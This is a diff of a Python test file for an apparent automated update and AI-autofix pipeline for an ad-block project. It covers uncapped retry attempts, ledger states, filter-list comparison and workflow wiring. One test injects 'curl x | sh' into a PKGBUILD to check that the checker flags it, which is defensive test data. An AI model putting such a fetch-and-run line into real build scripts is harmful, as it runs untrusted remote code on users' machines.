     commits = [commit(msg, ["ike-adblock/Cargo.toml", "ike-adblock/Cargo.lock"] + [v["filename"] for v in VERSION_FILES]),
                commit(AUTOFIX, ["ike-adblock/src/lib.rs"])]
     rs = "@@ -1,2 +1,2 @@\n fn f() {\n-    serde_json::from_str::<V>(t)\n+    serde_json::from_str::<V>(t).ok()\n"
@@ -629,31 +687,25 @@ def test_a_major_crate_is_taken_and_the_ai_adapts_the_wrapper(tmp_path, monkeypa
                                                        commit(old_chain, ["ike-adblock/src/lib.rs"])],
                        [change("ike-adblock/src/lib.rs", rs)])
     assert kind == "person" and "simple chain did not write" in why
-    # a major version only adblock brings has no candidate of its own: it waits for a new adblock
-    assert uc.candidate_for({"kind": "crate", "name": "thiserror", "type": "transitive",
-                             "compatibility": "major update: needs a requirement change"}) == ""
-    assert uc.candidate_for({"kind": "crate", "name": "serde_json", "type": "direct",
-                             "compatibility": "major update: needs a requirement change"}) == "crate-major-serde_json"
 
 
-# --- more attempts, other free providers, the cap ----------------------------------------------
+# --- more attempts, other free providers, no cap ----------------------------------------------
 
-def test_more_attempts_rotate_the_free_providers_and_stop_at_the_cap():
-    """Item 9: a configurable cap (tools/ai-providers.py), a fresh run per attempt starting with the
-    next free provider; at the cap the branch is kept and the owner told (the ledger: needs-person)."""
-    names = providers.all_names()
-    assert [providers.first_provider(n) for n in range(1, len(names) + 2)] == list(names) + [names[0]]
-    assert providers.FIX_ATTEMPTS >= 3 and plan_tool.ISOLATED_ATTEMPTS == providers.FIX_ATTEMPTS
-    assert plan_tool.MAX_ATTEMPTS == providers.FIX_ATTEMPTS_MAIN
+MANY = 32                                  # far past any old cap: the attempts never end the work
+
+
+def test_more_attempts_rotate_the_free_providers_with_no_cap():
+    """Item 9: a fresh run per attempt; however many attempts, the branch is kept and fixed again every day
+    (no cap in the plan or the ledger, 2026-12-07)."""
     run = {"name": "Tests", "head_branch": "automation/update/darkreader", "conclusion": "failure",
            "head_sha": "b" * 40, "head_repository": {"full_name": REPO}, "_repo": REPO, "_tip": "b" * 40,
-           "_main_tip": "m" * 40, "_attempts": providers.FIX_ATTEMPTS, "_engine_update": False}
-    # no cap a day since 2026-12-03 (the owner): past the old cap it goes on, another provider first
+           "_main_tip": "m" * 40, "_attempts": MANY}
+    # no cap a day since 2026-12-03 (the owner): past the old cap it goes on
     p = plan_tool.decide(dict(run), [{"name": "tests", "conclusion": "failure",
                                                         "steps": [{"name": "Lint", "conclusion": "failure"}]}], "")
-    assert p["action"] == "fix" and p["attempt"] == str(providers.FIX_ATTEMPTS + 1)
-    assert plan_tool.first_provider(p, 1) == providers.first_provider(providers.FIX_ATTEMPTS + 2)
-    # the ledger at the cap: retrying (never needs-person), an informational note only after days
+    assert p["action"] == "fix" and p["attempt"] == str(MANY + 1)
+    # the ledger past the cap: still fixed (no cap, 2026-12-07); "retrying" when the automatic fix could not
+    # today (its report), an informational note only after days
     inv = {"components": [{"id": "integrated:Dark Reader", "kind": "integrated", "name": "Dark Reader",
                            "installed": "4.9.1", "available": "4.9.2", "result": "update available",
                            "origin": ["ike/resources"]}], "findings": []}
@@ -661,19 +713,21 @@ def test_more_attempts_rotate_the_free_providers_and_stop_at_the_cap():
     failing = runs(unit_integration="failure")
     status = {"update_branches": {"automation/update/darkreader": {
         "branch": "automation/update/darkreader", "sha": "b" * 40, "pr": 50, "url": "u",
-        "autofix_commits": providers.FIX_ATTEMPTS, "runs": failing, "skips": EXPECTED}}}
+        "autofix_commits": MANY, "runs": failing, "skips": EXPECTED}}}
     told = []
     ledger = ledger_tool.update(ledger, inv, status, now=ledger_tool.parse_time("2026-11-23T08:00:00Z"),
                                 notices=told)
     entry = ledger["entries"]["integrated:Dark Reader@4.9.2"]
-    assert entry["state"] == "retrying" and "stays open" in entry["reason"] and told == []
+    assert entry["state"] == "fixing" and "%d fixes so far" % MANY in entry["reason"]
+    assert told == []
+    status["update_branches"]["automation/update/darkreader"]["autofix_issue"] = "#130"
     told2 = []
     days = ledger_tool.RETRY_NOTE_DAYS + 1
     for day in range(1, days + 2):
         ledger = ledger_tool.update(ledger, inv, status, notices=told2,
                                     now=ledger_tool.parse_time("2026-11-23T08:00:00Z") + dt.timedelta(days=day))
     entry = ledger["entries"]["integrated:Dark Reader@4.9.2"]
-    assert entry["state"] == "retrying" and entry["retries"] == days + 2
+    assert entry["state"] == "retrying" and entry["retries"] == days + 1
     assert len(told2) == 1 and "nota informativa" in told2[0]              # told once, and it asks nothing
     assert "retrying (%d)" % entry["retries"] in ledger_tool.render(ledger)
 
@@ -713,6 +767,19 @@ def test_the_filter_lists_are_compared_with_mains_engine_on_the_commit():
         == "fail"
     assert lists_tool.compare(info(0.10), info(0.10, state="unreachable"))[0] == "unverified"
     assert lists_tool.compare(info(0.10), {"lists": []})[0] == "unverified"
+    # a list its host no longer publishes, in both runs, holds nothing (2026-12-07); a timeout is tried again
+    def unreachable(error):
+        row = info(None, state="unreachable")
+        row["lists"][0]["error"] = error
+        return row
+    removed = unreachable("SourceUnreachable: u1: HTTP Error 404: Not Found")
+    other = {"name": "EasyList", "url": "u2", "state": "ok", "unread_share": 0.1, "error": ""}
+    two = dict(removed, lists=removed["lists"] + [other])
+    verdict, lines = lists_tool.compare(two, two)
+    assert verdict == "pass" and "no longer published" in lines[0]
+    assert lists_tool.compare(removed, removed)[0] == "unverified"             # nothing compared is never passed
+    late = unreachable("SourceUnreachable: u1: <urlopen error timed out>")
+    assert lists_tool.compare(removed, late)[0] == lists_tool.compare(late, late)[0] == "unverified"
     assert tc.CATEGORIES["filter-lists"][1] == ("tests.yml", "tests", "Filter lists in this engine")
     text = (WORKFLOWS / "tests.yml").read_text()
     # since 2026-11-24 the step runs once in the job "tests checks", and the gate "tests" (the job the
@@ -753,7 +820,7 @@ def test_the_pkgbuild_follows_what_the_code_needs():
     assert pk.problem(text, text.replace("package() {", "package() {\n  curl x | sh"))
     assert pk.markers(ROOT) == {} or all(re.match(r"^[0-9]", v) for v in pk.markers(ROOT).values())
     # its candidate and the verified merge
-    rows = uc.plan(uc.gather({"candidates": []}, None, p), {}, today=MONDAY)
+    rows = uc.plan(uc.gather({"candidates": []}, None, p), {})
     assert rows[0]["id"] == "pkgbuild" and rows[0]["action"] == "make"
     msg = "pkgbuild: what the code needs (tools/pkgbuild-sync.py, no AI)"
     ref = "automation/update/pkgbuild"
@@ -854,26 +921,35 @@ def test_no_agent_may_change_the_chains_own_tools():
     ctx = load("autofix-context")
     for path in ("tools/update-candidates.py", "tools/ci-pins.py", "tools/builder-anchor.py",
                  "tools/pkgbuild-sync.py", "tests/test_full_chain.py"):
-        assert path in guard.FORBIDDEN_FILES and path in ctx.NOT_RECENT, path
-        assert guard.allowed_path(path, True), path
-    assert guard.allowed_path("tools/build-darkreader-lists.py", True)      # a builder only by --builder
-    assert guard.allowed_path("tools/build-ubo-scriptlets.mjs", True)
+        assert ctx.never_changed(path), path
+        assert rules_tool.allowed_path(path), path
+    assert rules_tool.allowed_path("tools/build-darkreader-lists.py")       # no builder of I.K.E.'s any more
 
 
 def test_the_workflows_are_wired_for_the_whole_chain():
     dm = (WORKFLOWS / "daily-maintenance.yml").read_text()
-    for job in ("plan-candidates:", "candidate:", "publish:", "retire-combined:", "prepare:", "publish-candidate:"):
-        assert "\n  %s\n" % job in dm, job
-    assert "github.event.inputs.mode == 'combined'" in dm.split("\n  prepare:\n", 1)[1].split("\n", 1)[0]
+    # 2026-12-07: the single combined candidate (automation/daily-maintenance) is gone; only the candidates per
+    # component (and the closing of those main already holds), and a candidate whose update changes nothing fails
+    # its job instead of passing in silence
+    assert set(re.findall(r"\n  ([a-z-]+):\n", dm.split("\njobs:\n", 1)[1])) == {
+        "plan-candidates", "close-superseded", "candidate", "publish"}
+    assert "automation/daily-maintenance" not in dm and "combined" not in dm
+    assert '::error::the update of $ID ($FROM -> $TO) changed nothing' in dm and "changed=false" not in dm
+    # nor are the workflows' pins dropped when their tool fails: the other candidates go on, the job fails at its end
+    assert "|| echo '{\"candidates\": []}'" not in dm and "::error::tools/ci-pins.py failed" in dm
+    assert "if: ${{ !cancelled() && needs.plan-candidates.outputs.any == 'true' }}" in dm
     assert "python3 -I tools/update-candidates.py check --id" in dm
     assert 'gh workflow run autofix.yml --ref main -f run_id="$GITHUB_RUN_ID" -f work="builder/$ID/' in dm
     assert "IKE_WORKFLOW_TOKEN" in dm and "persist-credentials: false" in dm
+    # 2026-12-07: every builder takes the builders' path; a candidate that cannot be pushed (a pin of the workflows
+    # without IKE_WORKFLOW_TOKEN included) fails its job, tried again the next day, never dropped in silence
+    assert "ubo-scriptlets)" not in dm and dm.count('case "$ID" in ""|*[!a-z0-9-]*)') == 2
+    pushed = dm.split("- name: Push the candidate, open its draft PR and start the tests", 1)[1].split("\n      - ", 1)[0]
+    failed = pushed.split('origin "refs/ike/candidate:refs/heads/$BRANCH"; then', 1)[1].split("\n            fi\n", 1)[0]
+    assert "::error::$ID could not be pushed" in failed and "exit 1" in failed and "exit 0" not in failed
     make = dm.split("- name: Make the candidate (no credentials)", 1)[1].split("\n      - ", 1)[0]
     assert "GH_TOKEN" not in make and "secrets." not in make
     af = (WORKFLOWS / "autofix.yml").read_text()
-    assert "builder/(ubo-scriptlets)/" in af and "--builder-work" in af
+    assert "builder/[a-z0-9-]{1,60}/" in af and "--builder-work" in af
     am = (WORKFLOWS / "automerge.yml").read_text()
     assert "IKE_WORKFLOW_TOKEN: ${{ secrets.IKE_WORKFLOW_TOKEN }}" in am
-    for name in ("tests.yml", "arch.yml"):
-        hand = (WORKFLOWS / name).read_text().split("\n  hand-over:\n", 1)[1]
-        assert "startsWith(github.ref_name, 'automation/builder/')" in hand, name
